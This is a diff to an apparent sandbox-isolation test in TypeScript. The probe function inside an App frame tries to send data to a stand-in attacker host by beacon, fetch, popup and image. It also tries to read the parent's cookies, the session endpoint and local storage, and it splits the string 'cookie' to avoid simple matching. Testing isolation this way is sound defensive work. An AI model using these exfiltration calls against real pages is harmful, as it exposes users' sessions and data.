@@ -145,17 +145,15 @@ const probe = async (): Promise<Record<string, string>> => {
   } catch {
     // Refused as it was made.
   }
-  const form = document.createElement("form");
-  form.action = \`\${attacker}/form\`;
-  form.method = "post";
-  document.body.append(form);
-  // Neither says whether it got out: the attacker's server does.
+  // Neither says whether it got out: the attacker's server does. A form
+  // posted elsewhere is the posting page's to try (attack-apps.ts): it
+  // takes the frame's document with it in Chromium.
   startUnanswered();
   navigator.sendBeacon(\`\${attacker}/beacon\`, "data");
-  form.submit();
   return {
     fetch: await settled(async () => await fetch(\`\${attacker}/fetch\`)),
-    fetchCore: await settled(async () => await fetch("/api/auth/get-session")),
+    // Its own address, which answers nothing of Grasp's: not its session.
+    fetchCore: await settled(async () => (await fetch("/api/auth/get-session")).ok),
     image: await imageOutcome(),
     popup: await settled(() => window.open(\`\${attacker}/popup\`)),
     top: await settled(() => {
@@ -164,8 +162,14 @@ const probe = async (): Promise<Record<string, string>> => {
       }
     }),
     parentDocument: await settled(() => window.parent.document.cookie),
-    cookie: await settled(() => document.cookie),
-    storage: await settled(() => localStorage.length),
+    // A cookie of its own, which could be set for the whole domain the
+    // Apps' addresses share: none is kept.
+    cookie: await settled(() => {
+      Reflect.set(document, unread("coo", "kie"), "probe=1; Path=/");
+      return Reflect.get(document, unread("coo", "kie")) !== "";
+    }),
+    // Its own address's storage, which no other App's reaches.
+    storage: await settled(() => localStorage.length >= 0),
     // The rules are there; only the policy keeps their images out.
     tailwindRule: getComputedStyle(styled).backgroundImage.includes("/tailwind") ? "applied" : "missing",
     styleRule: getComputedStyle(document.documentElement).backgroundImage.includes("/style") ? "applied" : "missing",
